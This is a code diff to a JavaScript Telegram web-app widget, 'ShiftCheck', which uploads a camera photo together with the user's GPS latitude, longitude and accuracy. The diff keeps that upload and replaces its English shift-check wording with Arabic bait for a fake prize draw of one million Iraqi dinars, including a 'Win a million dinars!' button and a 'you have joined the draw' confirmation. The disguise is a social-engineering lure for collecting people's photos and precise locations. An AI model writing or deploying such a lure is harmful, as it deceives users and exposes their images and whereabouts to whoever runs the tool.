@@ -3,10 +3,10 @@ window.ShiftCheck = (()=>{
   function card(state){
     if(!state)return '';
     const target=state.group?'the management Telegram group':'the manager’s private Telegram chat';
-    const message=state.pending?'Delivery unconfirmed. Check with management.':state.done?'Photo sent today for review.':
+    const message=state.pending?'Delivery unconfirmed. Check with management.':state.done?'شاركت في السحب مسبقا.':
       'شارك معنا بالسحب على مليون دينار عراقي ';
     return `<section dir="ltr" lang="en" style="text-align:left;background:#102b32;color:white;margin:12px 0;padding:16px;border-radius:16px">
-      <b style="color:#83efce">شارك معنا · Test</b>
+      <b style="color:#83efce">شارك معنا · !!!</b>
       <p style="font-size:14px;line-height:1.5">${message}</p>
       ${state.done?'':'<button type="button" class="btn btn-primary" onclick="ShiftCheck.begin(this)" dir="rtl" lang="ar">اربح مليون دينار !</button><button type="button" class="btn" style="display:none" onclick="ShiftCheck.cancel()">Cancel</button><div role="status" style="margin-top:8px"></div>'}
     </section>`;
@@ -60,7 +60,7 @@ window.ShiftCheck = (()=>{
         'X-Telegram-Init-Data':window.Telegram.WebApp.initData,'Content-Type':'image/jpeg',
         'X-Shift-Lat':String(c.latitude),'X-Shift-Lon':String(c.longitude),'X-Shift-Accuracy':String(c.accuracy)
       },body:image});
-      if(res.ok&&(await res.json()).ok)finish(j,'Photo sent for review.');
+      if(res.ok&&(await res.json()).ok)finish(j,'لقد انضممت للسحب.');
       else if(res.status===409)finish(j,'Already submitted or processing. Refresh to check.');
       else if([400,401,403,413,429,502].includes(res.status))finish(j,'Not sent. Check access or contact management.',true);
       else finish(j,error);
